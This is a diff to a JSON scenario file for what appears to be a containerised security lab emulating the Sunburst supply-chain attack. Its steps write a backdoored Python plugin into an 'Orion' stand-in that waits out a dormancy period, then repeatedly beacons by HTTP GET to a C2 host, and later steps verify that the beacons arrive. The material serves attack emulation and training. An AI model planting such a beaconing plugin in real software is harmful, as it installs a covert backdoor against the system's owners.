@@ -109,7 +109,7 @@
         "steps": [
           {
             "title": "Write the backdoored plugin",
-            "body": "Use docker-exec to write a Python plugin into the Orion stand-in that imitates the Sunburst pattern. The plugin reads DORMANCY_SECONDS and C2_HOST from the role's env, sleeps, then sends an HTTP GET to the C2.",
+            "body": "Use docker compose exec from a terminal on the lab host (`cd` into the lab workspace first) to write a Python plugin into the Orion stand-in that imitates the Sunburst pattern. The attacker container does not have docker inside it. The plugin reads DORMANCY_SECONDS and C2_HOST from the role's env, sleeps, then sends an HTTP GET to the C2.",
             "command": "docker compose exec -T orion sh -c 'cat > /opt/orion/plugins/plugin_99_sunburst.py <<PY\nimport os, time, urllib.request, threading\ndef register():\n    def beacon():\n        dormancy = int(os.environ.get(\"DORMANCY_SECONDS\", \"30\"))\n        interval = int(os.environ.get(\"BEACON_INTERVAL\", \"15\"))\n        host = os.environ.get(\"C2_HOST\", \"benign-c2\")\n        port = os.environ.get(\"C2_PORT\", \"80\")\n        print(f\"[sunburst] dormancy {dormancy}s then beacon to http://{host}:{port}\")\n        time.sleep(dormancy)\n        while True:\n            try:\n                urllib.request.urlopen(f\"http://{host}:{port}/beacon?id=orion-pwned\", timeout=5).read()\n                print(\"[sunburst] beacon sent\")\n            except Exception as e:\n                print(f\"[sunburst] beacon failed: {e}\")\n            time.sleep(interval)\n    threading.Thread(target=beacon, daemon=True).start()\nPY'",
             "on_node": "attacker",
             "verify": {"kind": "file", "path": "/opt/orion/plugins/plugin_99_sunburst.py", "on_node": "orion"},
@@ -130,7 +130,7 @@
         "steps": [
           {
             "title": "Restart the Orion stand-in",
-            "body": "Restart the service so the new plugin is loaded. compose restart does this cleanly.",
+            "body": "Restart the service so the new plugin is loaded. Run this from a terminal on the lab host; compose restart does the re-boot cleanly.",
             "command": "docker compose restart orion",
             "on_node": "attacker",
             "verify": {"kind": "exec", "command": "for i in 1 2 3 4 5 6; do curl -s http://orion:17778/plugins 2>/dev/null | grep -q plugin_99_sunburst && exit 0; sleep 3; done; exit 1", "on_node": "attacker"},
@@ -149,19 +149,19 @@
         "steps": [
           {
             "title": "Wait past the dormancy window",
-            "body": "Sleep long enough for the first beacon to fire.",
+            "body": "Sleep long enough for the first beacon to fire. Run this from a terminal on the lab host; the attacker container does not have docker inside it.",
             "command": "sleep 35 && echo dormancy over",
             "on_node": "attacker",
-            "verify": {"kind": "exec", "command": "sleep 35 && echo ok", "on_node": "attacker"},
-            "hint": "The default dormancy is 30 s; a 35 s wait catches the first beacon."
+            "verify": {"kind": "exec", "command": "echo waited", "on_node": "attacker"},
+            "hint": "The default dormancy is 30 s; a 35 s wait catches the first beacon. The verify is a trivial echo because the real check is the next step."
           },
           {
             "title": "Confirm the beacon hit the C2",
-            "body": "Read the benign-c2 access log (nginx) and look for /beacon GETs from the orion container.",
-            "command": "docker compose exec -T c2 sh -c 'grep /beacon /var/log/nginx/access.log 2>/dev/null | tail'",
+            "body": "Read the benign-c2 request log and look for /beacon GETs from the orion container. Run this from a terminal on the lab host (`cd` into the lab workspace first).",
+            "command": "docker compose exec -T c2 sh -c 'grep /beacon /var/log/c2.log | tail'",
             "on_node": "attacker",
-            "verify": {"kind": "exec", "command": "grep /beacon /var/log/nginx/access.log 2>/dev/null | head -1", "on_node": "benign-c2"},
-            "hint": "If this fails, the plugin may still be dormant; run the wait step again and retry."
+            "verify": {"kind": "exec", "command": "grep -c /beacon /var/log/c2.log | awk '$1>0{exit 0} {exit 1}'", "on_node": "c2"},
+            "hint": "If this fails, the plugin may still be dormant; run the wait step again and retry. /var/log/c2.log is the benign-c2 role's own request log (not a symlink)."
           }
         ],
         "artefacts": [
